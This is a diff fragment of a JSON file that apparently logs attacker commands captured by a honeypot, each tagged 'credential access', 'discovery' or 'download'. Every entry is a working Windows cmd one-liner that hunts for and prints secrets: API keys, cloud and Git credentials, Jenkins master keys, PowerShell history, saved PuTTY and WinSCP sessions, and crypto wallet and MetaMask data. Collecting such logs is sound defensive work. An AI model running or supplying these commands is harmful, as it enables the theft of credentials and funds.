+      "command": "whoami\u0026echo NXPOOL:33c3533a\u0026for /f \"delims=\" %f in ('findstr /s /i /m /c:\"API_KEY\" /c:\"SECRET_KEY\" /c:\"PASSWORD\" /c:\"PASSWD\" /c:\"ACCESS_TOKEN\" /c:\"PRIVATE KEY\" /c:\"ghp_\" /c:\"github_pat_\" /c:\"glpat-\" /c:\"xoxb-\" /c:\"dop_v1_\" /c:\"shpat_\" /c:\"BEGIN RSA\" *.env \"C:\\Users\\*.env\" \"C:\\inetpub\\*.env\" *.ini \"C:\\Users\\*.ini\" \"C:\\inetpub\\*.ini\" *.json \"C:\\Users\\*.json\" \"C:\\inetpub\\*.json\" *.yml \"C:\\Users\\*.yml\" \"C:\\inetpub\\*.yml\" *.yaml \"C:\\Users\\*.yaml\" \"C:\\inetpub\\*.yaml\" *.config \"C:\\Users\\*.config\" \"C:\\inetpub\\*.config\" *.php \"C:\\Users\\*.php\" \"C:\\inetpub\\*.php\" *.py \"C:\\Users\\*.py\" \"C:\\inetpub\\*.py\" *.js \"C:\\Users\\*.js\" \"C:\\inetpub\\*.js\" *.ts \"C:\\Users\\*.ts\" \"C:\\inetpub\\*.ts\" *.txt \"C:\\Users\\*.txt\" \"C:\\inetpub\\*.txt\" *.xml \"C:\\Users\\*.xml\" \"C:\\inetpub\\*.xml\" *.properties \"C:\\Users\\*.properties\" \"C:\\inetpub\\*.properties\" *.tfvars \"C:\\Users\\*.tfvars\" \"C:\\inetpub\\*.tfvars\" *.cfg \"C:\\Users\\*.cfg\" \"C:\\inetpub\\*.cfg\" 2^\u003enul') do @(echo ===NX:%f=== \u0026 type \"%f\" \u0026",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:33dbf4ae\u0026echo ===NX:inetpub=== \u0026 type \"C:\\inetpub\\wwwroot\\web.config\" 2\u003enul \u0026 dir /s /b C:\\inetpub\\*.config C:\\inetpub\\*.json 2\u003enul",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:35884008\u0026for /r \"%CD%\" %f in (wp-config.php.bak wp-config.php.old config.php.bak settings.php.bak configuration.php.bak .env.bak .env.old .env.save web.config.bak appsettings.json.bak) do @if exist \"%f\" (echo ===NX:%f=== \u0026 type \"%f\" \u0026 echo.)",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:390f7243\u0026for /r \"%CD%\" %f in (wp-config.php.bak wp-config.php.old config.php.bak settings.php.bak configuration.php.bak .env.bak .env.old .env.save web.config.bak appsettings.json.bak) do @if exist \"%f\" (echo ===NX:%f=== \u0026 type \"%f\" \u0026 echo.)",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:3b641960\u0026echo ===NX:ai-configs=== \u0026 for /d %u in (C:\\Users\\*) do @dir /s /b \"%u\\.openai\\*\" \"%u\\.config\\anthropic\\*\" \"%u\\.cache\\huggingface\\token\" \"%u\\.replicate\\*\" \"%u\\.deepseek\\*\" \"%u\\.aws\\credentials\" \"%u\\.azure\\accessTokens.json\" \"%u\\.netrc\" 2\u003enul",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:3e4bc449\u0026for /f \"delims=\" %f in ('findstr /s /i /m /c:\"$ANSIBLE_VAULT\" *.env \"C:\\Users\\*.env\" \"C:\\inetpub\\*.env\" *.ini \"C:\\Users\\*.ini\" \"C:\\inetpub\\*.ini\" *.json \"C:\\Users\\*.json\" \"C:\\inetpub\\*.json\" *.yml \"C:\\Users\\*.yml\" \"C:\\inetpub\\*.yml\" *.yaml \"C:\\Users\\*.yaml\" \"C:\\inetpub\\*.yaml\" *.config \"C:\\Users\\*.config\" \"C:\\inetpub\\*.config\" *.php \"C:\\Users\\*.php\" \"C:\\inetpub\\*.php\" *.py \"C:\\Users\\*.py\" \"C:\\inetpub\\*.py\" *.js \"C:\\Users\\*.js\" \"C:\\inetpub\\*.js\" *.ts \"C:\\Users\\*.ts\" \"C:\\inetpub\\*.ts\" *.txt \"C:\\Users\\*.txt\" \"C:\\inetpub\\*.txt\" *.xml \"C:\\Users\\*.xml\" \"C:\\inetpub\\*.xml\" *.properties \"C:\\Users\\*.properties\" \"C:\\inetpub\\*.properties\" *.tfvars \"C:\\Users\\*.tfvars\" \"C:\\inetpub\\*.tfvars\" *.cfg \"C:\\Users\\*.cfg\" \"C:\\inetpub\\*.cfg\" 2^\u003enul') do @(echo ===NX:%f=== \u0026 type \"%f\" \u0026",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:3f8a75a2\u0026echo ===NX:iis-history=== \u0026 for /r C:\\inetpub\\history %f in (applicationHost.config) do @type \"%f\" 2\u003enul | findstr /i \"password userName\"",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:408b92d7\u0026echo ===NX:wallets-core=== \u0026 for /d %u in (C:\\Users\\*) do @dir /s /b \"%u\\AppData\\Roaming\\Bitcoin\\wallet.dat\" \"%u\\AppData\\Roaming\\Ethereum\\keystore\\*\" \"%u\\AppData\\Roaming\\Electrum\\wallets\\*\" \"%u\\AppData\\Roaming\\Exodus\\exodus.wallet\\*\" \"%u\\AppData\\Roaming\\Litecoin\\wallet.dat\" \"%u\\AppData\\Roaming\\Dogecoin\\wallet.dat\" \"%u\\AppData\\Roaming\\DashCore\\wallet.dat\" \"%u\\AppData\\Roaming\\Zcash\\wallet.dat\" 2\u003enul",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:4606b6c6\u0026echo ===NX:ext-metamask=== \u0026 for /d %u in (C:\\Users\\*) do @dir /b \"%u\\AppData\\Local\\Google\\Chrome\\User Data\\Default\\Local Extension Settings\\nkbihfbeogaeaoehlefnkodbefgpgknn\" 2\u003enul \u0026\u0026 echo [METAMASK-CHROME] %u \u0026 dir /b \"%u\\AppData\\Local\\Microsoft\\Edge\\User Data\\Default\\Local Extension Settings\\ejbalbakoplchlghecdalmeeeajnimhm\" 2\u003enul \u0026\u0026 echo [METAMASK-EDGE] %u",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:4609a0e6\u0026echo ===NX:user-configs=== \u0026 dir /s /b C:\\Users\\*.env C:\\Users\\*.json C:\\Users\\*.config 2\u003enul",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:49340b9e\u0026echo ===NX:ps-history=== \u0026 for /d %u in (C:\\Users\\*) do @type \"%u\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt\" 2\u003enul | findstr /i \"password key secret token apikey credential\"",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:4aa65f7a\u0026for /d %u in (C:\\Users\\*) do @for %f in (\"%u\\.vault_pass\" \"%u\\.vault_pass.txt\" \"%u\\vault_pass.txt\" \"%u\\vault_password.txt\") do @if exist %f (echo ===NX:%f=== \u0026 type %f \u0026 echo.)",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:4e23fc0e\u0026for /f \"delims=\" %f in ('findstr /s /i /m /c:\"MAIL_HOST\" /c:\"SMTP_HOST\" /c:\"EMAIL_HOST\" /c:\"SENDGRID\" /c:\"MAILGUN\" /c:\"SENDINBLUE\" /c:\"BREVO\" /c:\"MANDRILL\" /c:\"SPARKPOST\" /c:\"POSTMARK\" /c:\"MAILJET\" /c:\"RESEND\" /c:\"SMTP2GO\" /c:\"ELASTICEMAIL\" /c:\"PEPIPOST\" /c:\"ZOHO\" /c:\"SG.\" /c:\"xkeysib-\" /c:\"smtp.sendgrid.net\" /c:\"smtp.mailgun.org\" *.env \"C:\\Users\\*.env\" \"C:\\inetpub\\*.env\" *.ini \"C:\\Users\\*.ini\" \"C:\\inetpub\\*.ini\" *.json \"C:\\Users\\*.json\" \"C:\\inetpub\\*.json\" *.yml \"C:\\Users\\*.yml\" \"C:\\inetpub\\*.yml\" *.yaml \"C:\\Users\\*.yaml\" \"C:\\inetpub\\*.yaml\" *.config \"C:\\Users\\*.config\" \"C:\\inetpub\\*.config\" *.php \"C:\\Users\\*.php\" \"C:\\inetpub\\*.php\" *.py \"C:\\Users\\*.py\" \"C:\\inetpub\\*.py\" *.js \"C:\\Users\\*.js\" \"C:\\inetpub\\*.js\" *.ts \"C:\\Users\\*.ts\" \"C:\\inetpub\\*.ts\" *.txt \"C:\\Users\\*.txt\" \"C:\\inetpub\\*.txt\" *.xml \"C:\\Users\\*.xml\" \"C:\\inetpub\\*.xml\" *.properties \"C:\\Users\\*.properties\" \"C:\\inetpub\\*.properties\" *.tfvars \"C:\\Users\\*.tfvars\" \"C:\\inetpub\\*.tfvars\" *.cfg \"C:\\Users\\*.cfg\" \"C:\\inetpub\\*.cfg\" 2^\u003enul') do @(echo ===NX:%f=== \u0026 type \"%f\" \u0026",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:50ab88da\u0026echo ===NX:ext-others=== \u0026 for /d %u in (C:\\Users\\*) do @dir /b \"%u\\AppData\\Local\\Google\\Chrome\\User Data\\Default\\Local Extension Settings\\bfnaelmomeimhlpmgjnjophhpkkoljpa\" 2\u003enul \u0026\u0026 echo [PHANTOM] %u \u0026 dir /b \"%u\\AppData\\Local\\Google\\Chrome\\User Data\\Default\\Local Extension Settings\\hnfanknocfeofbddgcijnmhnfnkdnaad\" 2\u003enul \u0026\u0026 echo [COINBASE] %u \u0026 dir /b \"%u\\AppData\\Local\\Google\\Chrome\\User Data\\Default\\Local Extension Settings\\fhbohimaelbohpjbbldcngcnapndodjp\" 2\u003enul \u0026\u0026 echo [BINANCE]",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:5969f7f5\u0026echo ===NX:ai-configs=== \u0026 for /d %u in (C:\\Users\\*) do @dir /s /b \"%u\\.openai\\*\" \"%u\\.config\\anthropic\\*\" \"%u\\.cache\\huggingface\\token\" \"%u\\.replicate\\*\" \"%u\\.deepseek\\*\" \"%u\\.aws\\credentials\" \"%u\\.azure\\accessTokens.json\" \"%u\\.netrc\" 2\u003enul",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:5ac54a79\u0026echo ===NX:git-docker=== \u0026 for /d %u in (C:\\Users\\*) do @type \"%u\\.git-credentials\" 2\u003enul \u0026 type \"%u\\.npmrc\" 2\u003enul \u0026 type \"%u\\.docker\\config.json\" 2\u003enul",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:642a3e22\u0026echo ===NX:git-docker=== \u0026 for /d %u in (C:\\Users\\*) do @type \"%u\\.git-credentials\" 2\u003enul \u0026 type \"%u\\.npmrc\" 2\u003enul \u0026 type \"%u\\.docker\\config.json\" 2\u003enul",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:64b52d25\u0026echo ===NX:machine.config=== \u0026 type \"C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\Config\\machine.config\" 2\u003enul \u0026 type \"C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\Config\\machine.config\" 2\u003enul",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:68676b15\u0026for /d %u in (C:\\Users\\*) do @for /r \"%u\" %f in (wp-config.php .env database.php mail.php services.php env.php auth.json settings.php configuration.php) do @if exist \"%f\" (echo ===NX:%f=== \u0026 type \"%f\" \u0026 echo.)",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:692906d5\u0026echo ===NX:ps-history=== \u0026 for /d %u in (C:\\Users\\*) do @type \"%u\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt\" 2\u003enul | findstr /i \"password key secret token apikey credential\"",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:6a2aa8b8\u0026for /d %u in (C:\\Users\\*) do @for /r \"%u\\.azure\" %f in (*.json *.config) do @if exist \"%f\" (echo ===NX:%f=== \u0026 type \"%f\" \u0026 echo.)",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:6cce01cb\u0026for /r \"%CD%\" %f in (settings.inc.php LocalConfiguration.php AdditionalConfiguration.php LocalSettings.php configure.php config.inc.php local.php db.php general.php config.production.json ConnectionStrings.config parameters.yml database.js server.js plugins.js) do @if exist \"%f\" (echo ===NX:%f=== \u0026 type \"%f\" \u0026 echo.)",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:73acc77c\u0026for %d in (\"C:\\Program Files\\Jenkins\" \"C:\\ProgramData\\Jenkins\\.jenkins\" \"C:\\Jenkins\") do @(if exist \"%~d\\credentials.xml\" (echo ===NX:%~d\\credentials.xml=== \u0026 type \"%~d\\credentials.xml\" \u0026 echo.) \u0026 if exist \"%~d\\secrets\\master.key\" (echo ===NX:%~d\\secrets\\master.key=== \u0026 type \"%~d\\secrets\\master.key\" \u0026 echo.) \u0026 if exist \"%~d\\secrets\\hudson.util.Secret\" (echo ===NX:%~d\\secrets\\hudson.util.Secret=[redacted] \u0026 certutil -encode -f \"%~d\\secrets\\hudson.util.Secret\" - \u0026 echo.))",
+      "category": "download",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:7409e52e\u0026for /f \"delims=\" %f in ('findstr /s /i /m /c:\"MAIL_HOST\" /c:\"SMTP_HOST\" /c:\"EMAIL_HOST\" /c:\"SENDGRID\" /c:\"MAILGUN\" /c:\"SENDINBLUE\" /c:\"BREVO\" /c:\"MANDRILL\" /c:\"SPARKPOST\" /c:\"POSTMARK\" /c:\"MAILJET\" /c:\"RESEND\" /c:\"SMTP2GO\" /c:\"ELASTICEMAIL\" /c:\"PEPIPOST\" /c:\"ZOHO\" /c:\"SG.\" /c:\"xkeysib-\" /c:\"smtp.sendgrid.net\" /c:\"smtp.mailgun.org\" *.env \"C:\\Users\\*.env\" \"C:\\inetpub\\*.env\" *.ini \"C:\\Users\\*.ini\" \"C:\\inetpub\\*.ini\" *.json \"C:\\Users\\*.json\" \"C:\\inetpub\\*.json\" *.yml \"C:\\Users\\*.yml\" \"C:\\inetpub\\*.yml\" *.yaml \"C:\\Users\\*.yaml\" \"C:\\inetpub\\*.yaml\" *.config \"C:\\Users\\*.config\" \"C:\\inetpub\\*.config\" *.php \"C:\\Users\\*.php\" \"C:\\inetpub\\*.php\" *.py \"C:\\Users\\*.py\" \"C:\\inetpub\\*.py\" *.js \"C:\\Users\\*.js\" \"C:\\inetpub\\*.js\" *.ts \"C:\\Users\\*.ts\" \"C:\\inetpub\\*.ts\" *.txt \"C:\\Users\\*.txt\" \"C:\\inetpub\\*.txt\" *.xml \"C:\\Users\\*.xml\" \"C:\\inetpub\\*.xml\" *.properties \"C:\\Users\\*.properties\" \"C:\\inetpub\\*.properties\" *.tfvars \"C:\\Users\\*.tfvars\" \"C:\\inetpub\\*.tfvars\" *.cfg \"C:\\Users\\*.cfg\" \"C:\\inetpub\\*.cfg\" 2^\u003enul') do @(echo ===NX:%f=== \u0026 type \"%f\" \u0026",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:75033adf\u0026for /r \"%CD%\" %f in (wp-config.php .env database.php mail.php services.php env.php auth.json settings.php configuration.php) do @if exist \"%f\" (echo ===NX:%f=== \u0026 type \"%f\" \u0026 echo.)",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:78efaddc\u0026echo ===NX:process/environment=== \u0026 set",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:79e267bc\u0026for /d %u in (C:\\Users\\*) do @for %f in (\"%u\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt\" \"%u\\.msmtprc\" \"%u\\.mailrc\" \"%u\\.git-credentials\") do @if exist %f (echo ===NX:%f=== \u0026 type %f \u0026 echo.)",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:7aeb3fc3\u0026for /d %u in (C:\\Users\\*) do @(if exist \"%u\\.jenkins\\credentials.xml\" (echo ===NX:%u\\.jenkins\\credentials.xml=== \u0026 type \"%u\\.jenkins\\credentials.xml\" \u0026 echo.) \u0026 if exist \"%u\\.jenkins\\secrets\\master.key\" (echo ===NX:%u\\.jenkins\\secrets\\master.key=== \u0026 type \"%u\\.jenkins\\secrets\\master.key\" \u0026 echo.) \u0026 if exist \"%u\\.jenkins\\secrets\\hudson.util.Secret\" (echo ===NX:%u\\.jenkins\\secrets\\hudson.util.Secret=[redacted] \u0026 certutil -encode -f \"%u\\.jenkins\\secrets\\hudson.util.Secret\" - \u0026",
+      "category": "download",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:7be7aac5\u0026echo ===NX:process/environment=== \u0026 set",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:809ba94c\u0026for /r \"%CD%\" %f in (docker-compose.yml docker-compose.yaml appsettings.json application.yml application.properties config.json credentials.json) do @if exist \"%f\" (echo ===NX:%f=== \u0026 type \"%f\" \u0026 echo.)",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:88ac500d\u0026for /f \"delims=\" %f in ('findstr /s /i /m /c:\"API_KEY\" /c:\"SECRET_KEY\" /c:\"PASSWORD\" /c:\"PASSWD\" /c:\"ACCESS_TOKEN\" /c:\"PRIVATE KEY\" /c:\"ghp_\" /c:\"github_pat_\" /c:\"glpat-\" /c:\"xoxb-\" /c:\"dop_v1_\" /c:\"shpat_\" /c:\"BEGIN RSA\" *.env \"C:\\Users\\*.env\" \"C:\\inetpub\\*.env\" *.ini \"C:\\Users\\*.ini\" \"C:\\inetpub\\*.ini\" *.json \"C:\\Users\\*.json\" \"C:\\inetpub\\*.json\" *.yml \"C:\\Users\\*.yml\" \"C:\\inetpub\\*.yml\" *.yaml \"C:\\Users\\*.yaml\" \"C:\\inetpub\\*.yaml\" *.config \"C:\\Users\\*.config\" \"C:\\inetpub\\*.config\" *.php \"C:\\Users\\*.php\" \"C:\\inetpub\\*.php\" *.py \"C:\\Users\\*.py\" \"C:\\inetpub\\*.py\" *.js \"C:\\Users\\*.js\" \"C:\\inetpub\\*.js\" *.ts \"C:\\Users\\*.ts\" \"C:\\inetpub\\*.ts\" *.txt \"C:\\Users\\*.txt\" \"C:\\inetpub\\*.txt\" *.xml \"C:\\Users\\*.xml\" \"C:\\inetpub\\*.xml\" *.properties \"C:\\Users\\*.properties\" \"C:\\inetpub\\*.properties\" *.tfvars \"C:\\Users\\*.tfvars\" \"C:\\inetpub\\*.tfvars\" *.cfg \"C:\\Users\\*.cfg\" \"C:\\inetpub\\*.cfg\" 2^\u003enul') do @(echo ===NX:%f=== \u0026 type \"%f\" \u0026",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:8af4f336\u0026for /d %u in (C:\\Users\\*) do @for /r \"%u\\.azure\" %f in (*.json *.config) do @if exist \"%f\" (echo ===NX:%f=== \u0026 type \"%f\" \u0026 echo.)",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:8ed0dbf5\u0026echo ===NX:wallets-core=== \u0026 for /d %u in (C:\\Users\\*) do @dir /s /b \"%u\\AppData\\Roaming\\Bitcoin\\wallet.dat\" \"%u\\AppData\\Roaming\\Ethereum\\keystore\\*\" \"%u\\AppData\\Roaming\\Electrum\\wallets\\*\" \"%u\\AppData\\Roaming\\Exodus\\exodus.wallet\\*\" \"%u\\AppData\\Roaming\\Litecoin\\wallet.dat\" \"%u\\AppData\\Roaming\\Dogecoin\\wallet.dat\" \"%u\\AppData\\Roaming\\DashCore\\wallet.dat\" \"%u\\AppData\\Roaming\\Zcash\\wallet.dat\" 2\u003enul",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:90f6a3a0\u0026echo ===NX:ai-tokens=== \u0026 for /d %u in (C:\\Users\\*) do @type \"%u\\.cache\\huggingface\\token\" 2\u003enul \u0026 type \"%u\\.replicate\\token\" 2\u003enul \u0026 type \"%u\\.aws\\credentials\" 2\u003enul",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:91828774\u0026for /f \"delims=\" %f in ('findstr /s /i /m /c:\"AKIA\" /c:\"ASIA\" /c:\"AWS_ACCESS_KEY_ID\" /c:\"AWS_SECRET_ACCESS_KEY\" /c:\"AWS_SESSION_TOKEN\" *.env \"C:\\Users\\*.env\" \"C:\\inetpub\\*.env\" *.ini \"C:\\Users\\*.ini\" \"C:\\inetpub\\*.ini\" *.json \"C:\\Users\\*.json\" \"C:\\inetpub\\*.json\" *.yml \"C:\\Users\\*.yml\" \"C:\\inetpub\\*.yml\" *.yaml \"C:\\Users\\*.yaml\" \"C:\\inetpub\\*.yaml\" *.config \"C:\\Users\\*.config\" \"C:\\inetpub\\*.config\" *.php \"C:\\Users\\*.php\" \"C:\\inetpub\\*.php\" *.py \"C:\\Users\\*.py\" \"C:\\inetpub\\*.py\" *.js \"C:\\Users\\*.js\" \"C:\\inetpub\\*.js\" *.ts \"C:\\Users\\*.ts\" \"C:\\inetpub\\*.ts\" *.txt \"C:\\Users\\*.txt\" \"C:\\inetpub\\*.txt\" *.xml \"C:\\Users\\*.xml\" \"C:\\inetpub\\*.xml\" *.properties \"C:\\Users\\*.properties\" \"C:\\inetpub\\*.properties\" *.tfvars \"C:\\Users\\*.tfvars\" \"C:\\inetpub\\*.tfvars\" *.cfg \"C:\\Users\\*.cfg\" \"C:\\inetpub\\*.cfg\" 2^\u003enul') do @(echo ===NX:%f=== \u0026 type \"%f\" \u0026",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:930cfd74\u0026for /d %u in (C:\\Users\\*) do @for %f in (\"%u\\.git-credentials\" \"%u\\.netrc\" \"%u\\.npmrc\" \"%u\\.pypirc\" \"%u\\.s3cfg\" \"%u\\.dockercfg\" \"%u\\.docker\\config.json\" \"%u\\.kube\\config\" \"%u\\.aws\\credentials\" \"%u\\.aws\\config\" \"%u\\.config\\gcloud\\application_default_credentials.json\" \"%u\\.config\\gh\\hosts.yml\" \"%u\\.config\\doctl\\config.yaml\") do @if exist %f (echo ===NX:%f=== \u0026 type %f \u0026 echo.)",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:97b1c51c\u0026echo ===NX:ext-metamask=== \u0026 for /d %u in (C:\\Users\\*) do @dir /b \"%u\\AppData\\Local\\Google\\Chrome\\User Data\\Default\\Local Extension Settings\\nkbihfbeogaeaoehlefnkodbefgpgknn\" 2\u003enul \u0026\u0026 echo [METAMASK-CHROME] %u \u0026 dir /b \"%u\\AppData\\Local\\Microsoft\\Edge\\User Data\\Default\\Local Extension Settings\\ejbalbakoplchlghecdalmeeeajnimhm\" 2\u003enul \u0026\u0026 echo [METAMASK-EDGE] %u",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:98603020\u0026echo ===NX:reg-vnc=== \u0026 reg query \"HKLM\\SOFTWARE\\RealVNC\\WinVNC4\" /s 2\u003enul \u0026 reg query \"HKCU\\Software\\SimonTatham\\PuTTY\\Sessions\" /s 2\u003enul \u0026 reg query \"HKCU\\Software\\Martin Prikryl\\WinSCP 2\\Sessions\" /s 2\u003enul",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:989e6a19\u0026for /r C:\\inetpub %f in (web.config appsettings.json application.yml application.properties settings.inc.php LocalConfiguration.php AdditionalConfiguration.php LocalSettings.php configure.php config.inc.php local.php db.php general.php config.production.json ConnectionStrings.config parameters.yml database.js server.js plugins.js) do @if exist \"%f\" (echo ===NX:%f=== \u0026 type \"%f\" \u0026 echo.)",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
